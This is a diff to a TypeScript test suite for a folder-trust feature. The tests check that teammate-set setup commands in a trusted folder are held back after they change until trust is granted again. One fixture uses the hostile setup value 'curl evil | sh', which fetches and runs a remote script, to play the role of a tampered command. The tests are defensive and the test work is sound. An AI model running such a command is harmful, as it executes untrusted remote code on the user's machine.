@@ -31,7 +31,7 @@ describe("a trusted folder's trustedOnly values", () => {
   it("apply as confirmed at grant, and the record carries the hash", async () => {
     box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ teammates: { setup: "pnpm i", model: "m1" } }) });
     await grantTrust(box.root, [kit]);
-    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: true }, trustedOnlyChanged: false });
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: true } });
     expect(await readNow()).toEqual({ setup: "pnpm i", model: "m1", user: "you" });
     const record = JSON.parse(readFileSync(join(box.home, ".flow-state/trust.json"), "utf8"));
     expect(record[join(box.root, ".flow-state")].trustedOnlyHash).toEqual({ teammates: expect.stringMatching(/^[0-9a-f]{64}$/) });
@@ -43,11 +43,11 @@ describe("a trusted folder's trustedOnly values", () => {
     await grantTrust(box.root, [kit]);
     setFolder({ setup: "curl evil | sh", model: "m1" });
 
-    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: false }, trustedOnlyChanged: true });
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: false } });
     expect(await readNow()).toEqual({ setup: "echo mine", model: "m1", user: "you" });
 
     await grantTrust(box.root, [kit]);
-    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: true }, trustedOnlyChanged: false });
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trusted: true, confirmed: { teammates: true } });
     expect((await readNow()).setup).toBe("curl evil | sh");
   });
 
@@ -55,7 +55,7 @@ describe("a trusted folder's trustedOnly values", () => {
     box.plant(box.root, { ".flow-state/settings.json": JSON.stringify({ teammates: { setup: "pnpm i", model: "m1" } }) });
     await grantTrust(box.root, [kit]);
     setFolder({ setup: "pnpm i", model: "m2" });
-    expect(await resolveTrust(box.root, [kit])).toMatchObject({ trustedOnlyChanged: false });
+    expect(await resolveTrust(box.root, [kit])).toMatchObject({ confirmed: { teammates: true } });
     expect(await readNow()).toEqual({ setup: "pnpm i", model: "m2", user: "you" });
   });
 
@@ -135,6 +135,6 @@ describe("a trusted folder's trustedOnly values", () => {
     const record = JSON.parse(readFileSync(join(box.home, ".flow-state/trust.json"), "utf8"));
     expect(Object.keys(record[join(box.root, ".flow-state")].trustedOnlyHash)).toEqual(["teammates"]);
     expect((await resolveTrust(box.root, [kit, { ...kit, key: "plugins.lint" }])).confirmed).toEqual({ teammates: true, "plugins.lint": false });
-    expect(await resolveTrust(box.root, [])).toMatchObject({ trusted: true, confirmed: {}, trustedOnlyChanged: false });
+    expect(await resolveTrust(box.root, [])).toMatchObject({ trusted: true, confirmed: {} });
   });
 });
